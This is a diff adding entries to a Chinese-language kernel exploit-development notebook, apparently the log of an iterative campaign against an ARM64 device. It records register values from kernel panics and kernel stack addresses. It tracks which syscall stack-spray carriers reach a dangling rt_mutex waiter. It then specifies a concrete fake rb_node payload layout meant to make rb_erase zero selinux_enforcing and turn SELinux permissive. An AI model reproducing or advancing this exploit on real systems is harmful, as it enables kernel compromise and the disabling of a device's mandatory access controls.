@@ -2934,3 +2934,52 @@ adjust_prio_chain 在「未 armed 的 waiter」上的完整走法：
 3) 若确认没再进 ⇒ pbo 指向的是别的栈槽：用 G12_PS_MARK/ G12_NM_FILL 逐个载体做 x0 oracle，
    直到 x0 变成 0xdead…（此时 k 直接给出该载体相对 waiter 的偏移）。
 ```
+
+## A210–A213（round 1047）：★★★ 用 KP1602 寄存器把几何算清楚了
+
+### A212 几何铁证（KP1602 的两个寄存器）
+```
+base(g_cur 栈基) = 0xffffff8023370000
+x0 (rb_erase_cached 的 node) = 0xffffff8023373ce0  ⇒ node − base = **0x3ce0**
+x1 (&lock->waiters)          = 0xffffff8023370110  ⇒ x1 − lk(=base+0x100) = **0x10**
+⇒ ① **真实 waiter（悬垂 rt_waiter）= 栈基 + 0x3ce0**（A133 早记过"设备 node = 栈基+0x3ce0"；
+      A159 的 0x3b18 是误读：KP 里的 x4 落在**别的线程**的栈上，不能拿来当本线程 waiter）
+   ② 设备 rt_mutex 布局：wait_lock@0、waiters.rb_root@0x10、leftmost@0x18、owner@0x20
+   ③ MCAST 载体几何自洽：若 buf = 0x3c60 则 buf+0x80 = waiter、buf+0xb8 = waiter+0x38 = node+0x38 ✓（A164）
+```
+
+### A210 ppoll 载体（新增，未命中）
+```
+stamp_waiter 新增 G12_STAMP_PPOLL / G12_PP_N(≤30) / G12_PP_MARK / G12_PP_OFF
+（do_sys_poll 的 stack_pps[256]：用户 pollfd 数组逐字节可控）
+实测 KP1609：x0 = 0（lock=NULL）⇒ 未覆盖 waiter
+```
+
+### A211 adjtimex 载体（已有，未命中）
+```
+G12_STAMP_ADJ + G12_FLOCK=0xdead…77 ⇒ KP1608: x0 = 0x1c（垃圾），KP 里毒值 0 命中 ⇒ 未覆盖
+```
+
+### A213 已知 gc：各载体状态表
+```
+载体                 落点状态                            x0(lock) 实测
+sigreturn(pt_regs)   栈顶 ≈0x3eb0 以上，盖不到 0x3ce0?   0（毒值全 0 命中）
+pselect(640)         盖不到（即使按 WOFF=0x18 设）        0
+ppoll(30)            盖不到                              0
+adjtimex(208B)       盖不到                              0x1c
+sendmmsg(nm)         盖不到                              —
+MCAST(264B)          **buf+0xb8 确实落在 node+0x38**（o78: [5] 通过、lock=我们给的 base+0x100）
+                     ⇒ 唯一"锁槽命中"的载体；但 o78 erase 的 node->rb_right 仍是 0x214
+                     ⇒ 疑点：设备可能擦的是 **pi_tree_entry**（waiter+0x18，★2205 注释也这么说）
+```
+
+### 下一轮（一步，双写）
+```
+用 MCAST 载体，同时把 payload 写到 tree_entry 与 pi_tree 两套槽：
+  buf+0x80/0x88/0x90 = pc/right/left（tree_entry）
+  buf+0x98/0xa0/0xa8 = pc/right/left（pi_tree，waiter+0x18..0x28）
+  buf+0xb0 = task、buf+0xb8 = lock(base+0x100)
+  pc = 0xffffff800a4e51f8（parent = selinux_enforcing−8，偶数=red ⇒ rebalance=NULL）
+  right = 0（child=0 ⇒ 写 *(parent+8)=0）
+⇒ 无论设备擦 tree_entry 还是 pi_tree，都是同一次干净写；期望 getenforce=Permissive
+```
